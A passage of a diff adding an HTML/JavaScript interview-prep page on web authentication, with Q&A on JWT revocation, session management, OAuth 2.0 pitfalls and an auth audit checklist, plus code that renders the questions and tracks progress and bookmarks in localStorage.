+   a:'No — once you add a blacklist (or any server-side store), you have reintroduced state. The benefit of JWT being "stateless" (no DB lookup to verify) is gone. At that point, you are paying the cost of JWT complexity without the stateless benefit. For many systems, traditional sessions (session ID in Redis) are simpler and more revocable. JWT shines when: (1) multiple services trust the token without DB lookup, (2) token lifetime is short enough that revocation is acceptable to defer.'}
+],
+4:[
+  {q:'What is the difference between authentication and session management?',
+   a:'Authentication is a one-time event: "I am Baljeet, here are my credentials — please verify." Session management is the ongoing process of maintaining that verified state across multiple requests. After successful authentication, you need session management to remember the user is logged in. Poor session management can undermine perfect authentication: session fixation (attacker sets session ID before login), session hijacking (stolen cookie), no expiry, no regeneration after privilege escalation.'},
+  {q:'Is OAuth 2.0 secure by default?',
+   a:'No — the OAuth 2.0 spec has many optional features with dangerous defaults: (1) <code>alg: none</code> in JWT (libraries must reject), (2) Implicit flow — passes tokens in URL fragment (now deprecated), (3) Missing <code>state</code> parameter — CSRF attack on redirect, (4) Missing PKCE for public clients — code interception, (5) Long-lived tokens with no rotation, (6) Missing audience (<code>aud</code>) validation — token confusion attacks. OAuth is a framework, not a protocol — it requires careful implementation. Use certified libraries and follow the OAuth Security BCP (RFC 9700).'},
+  {q:'How would you audit an existing auth system for security flaws?',
+   a:'Systematic review: (1) Password storage — bcrypt with cost ≥ 10? (2) Transport — HTTPS everywhere, HSTS? (3) Cookies — httpOnly, Secure, SameSite? (4) JWT — algorithms explicit, expiry set, sensitive data not in payload? (5) CSRF protection — SameSite + tokens? (6) Rate limiting — login, registration, password reset? (7) Session management — regenerated on login, destroyed on logout? (8) Error messages — do they reveal user existence? (9) Logs — no passwords/tokens logged? (10) Dependencies — npm audit / OWASP Dependency Check. Use OWASP WSTG (Web Security Testing Guide) as a checklist.'}
+]
+};
+
+// ---- State ----
+const DONE_KEY = 'auth_prep_done';
+const BK_KEY   = 'auth_prep_bkd';
+let done = new Set(JSON.parse(localStorage.getItem(DONE_KEY)||'[]'));
+let bkd  = new Set(JSON.parse(localStorage.getItem(BK_KEY)||'[]'));
+let curLevel = 1;
+
+function renderQA(cid, level) {
+  const el = document.getElementById(cid);
+  if (!el) return;
+  el.innerHTML = QA[level].map(item => {
+    const isDone = done.has(item.id), isBkd = bkd.has(item.id);
+    return `<div class="qc${isDone?' done':''}${isBkd?' bkd':''}" data-level="${level}" id="qc_${item.id}">
+      <div class="qh" onclick="toggleQ('${item.id}')">
+        <span class="qn">${QA[level].indexOf(item)+1}</span>
+        <span class="qq">${item.q}</span>
+        <div class="qacts">
+          ${item.imp?'<span class="imp-tag">★ Important</span>':''}
+          <button class="bkbtn" onclick="event.stopPropagation();toggleBk('${item.id}')" title="Bookmark">${isBkd?'🔖':'🏷️'}</button>
+          <button class="dnbtn" onclick="event.stopPropagation();toggleDone('${item.id}')" title="Mark done">${isDone?'✅':'⬜'}</button>
+          <span class="arr">▶</span>
+        </div>
+      </div>
+      <div class="qb">
+        <span class="al">✍️ Answer:</span>
+        <div class="ans">${item.a}</div>
+        ${item.code?`<div class="cb"><pre>${item.code}</pre><span class="cbl">JS</span></div>`:''}
+        ${item.followup?`<div class="fu"><p>🔁 Follow-ups:</p><ul>${item.followup.map(f=>`<li>${f}</li>`).join('')}</ul></div>`:''}
+      </div>
+    </div>`;
+  }).join('');
+}
+
+function renderCoding(cid, level) {
+  const el = document.getElementById(cid);
+  if (!el) return;
+  el.innerHTML = CODE[level].map(item => `
+    <div class="cp" id="cp_${item.id}">
+      <div class="cph" onclick="toggleCP('${item.id}')">
+        <h3>${item.title}</h3>
+        <span class="diff-badge ${item.diff==='easy'?'easy':item.diff==='medium'?'med':'hard'}">${item.diff}</span>
+      </div>
+      <div class="cpb">
+        <p style="margin-bottom:10px">${item.desc}</p>
+        <div class="cb"><pre>${item.code}</pre><span class="cbl">JS</span></div>
+        <span class="cx">⚡ ${item.complexity}</span>
+      </div>
+    </div>`).join('');
+}
+
+function renderTricky(cid, level) {
+  const el = document.getElementById(cid);
+  if (!el || !TRICKY[level]) return;
+  el.innerHTML = TRICKY[level].map(item => `
+    <div class="trk">
+      <div class="tq">❓ ${item.q}</div>
+      <div>${item.a}</div>
+    </div>`).join('');
+}
+
+function renderStats(id, level) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  const qa = QA[level]||[], cd = CODE[level]||[], tr = TRICKY[level]||[];
+  const doneCount = qa.filter(q=>done.has(q.id)).length;
+  el.innerHTML = `
+    <div class="sc"><span class="sn">${qa.length}</span><span class="sl">Questions</span></div>
+    <div class="sc"><span class="sn">${cd.length}</span><span class="sl">Coding</span></div>
+    <div class="sc"><span class="sn">${tr.length}</span><span class="sl">Tricky</span></div>
+    <div class="sc"><span class="sn">${doneCount}/${qa.length}</span><span class="sl">Done</span></div>`;
+}
+
+function updateProgress() {
+  const all = Object.values(QA).flat();
+  const total = all.length, doneCount = all.filter(q=>done.has(q.id)).length;
+  document.getElementById('pb').style.width = total ? (doneCount/total*100)+'%' : '0%';
+  document.getElementById('ptxt').textContent = `${doneCount} / ${total} done`;
+  [1,2,3,4].forEach(l => {
+    const qs = QA[l]||[], dc = qs.filter(q=>done.has(q.id)).length;
+    const el = document.getElementById('pct'+l);
+    if (el) el.textContent = qs.length ? `${Math.round(dc/qs.length*100)}%` : '';
+  });
+  [1,2,3,4].forEach(l => renderStats('st'+l, l));
+}
+
+function toggleQ(id) {
+  const el = document.getElementById('qc_'+id);
+  if (el) el.classList.toggle('open');
+}
+
+function toggleCP(id) {
+  const el = document.getElementById('cp_'+id);
+  if (el) el.classList.toggle('open');
+}
+
+function toggleDone(id) {
+  done.has(id) ? done.delete(id) : done.add(id);
+  localStorage.setItem(DONE_KEY, JSON.stringify([...done]));
+  const el = document.getElementById('qc_'+id);
+  if (el) {
+    el.classList.toggle('done', done.has(id));
+    const btn = el.querySelector('.dnbtn');
+    if (btn) btn.textContent = done.has(id)?'✅':'⬜';
+  }
+  updateProgress();
+}
+
+function toggleBk(id) {
+  bkd.has(id) ? bkd.delete(id) : bkd.add(id);
+  localStorage.setItem(BK_KEY, JSON.stringify([...bkd]));
+  const el = document.getElementById('qc_'+id);
+  if (el) {
+    el.classList.toggle('bkd', bkd.has(id));
+    const btn = el.querySelector('.bkbtn');
+    if (btn) btn.textContent = bkd.has(id)?'🔖':'🏷️';
+  }
+}
+
+function go(level) {
+  curLevel = level;
+  document.querySelectorAll('.lc').forEach(el => el.classList.remove('on'));
+  const lc = document.getElementById('lc'+level);
+  if (lc) lc.classList.add('on');
+  document.querySelectorAll('.lbtn').forEach((b,i) => b.classList.toggle('on', i+1===level));
+}
+
+function resetProg() {
+  if (!confirm('Reset all progress?')) return;
+  done.clear(); bkd.clear();
+  localStorage.removeItem(DONE_KEY);
+  localStorage.removeItem(BK_KEY);
+  document.querySelectorAll('.qc').forEach(el => {
+    el.classList.remove('done','bkd');
+    const dn = el.querySelector('.dnbtn'); if(dn) dn.textContent='⬜';
+    const bk = el.querySelector('.bkbtn'); if(bk) bk.textContent='🏷️';
+  });
+  updateProgress();
+}
+
+(function init() {
+  [1,2,3,4].forEach(l => {
+    renderQA('qa'+l, l);
+    renderCoding('cp'+l, l);
+    renderTricky('trk'+l, l);
+  });
+  updateProgress();
+})();
+</script>
+</body>
+</html>
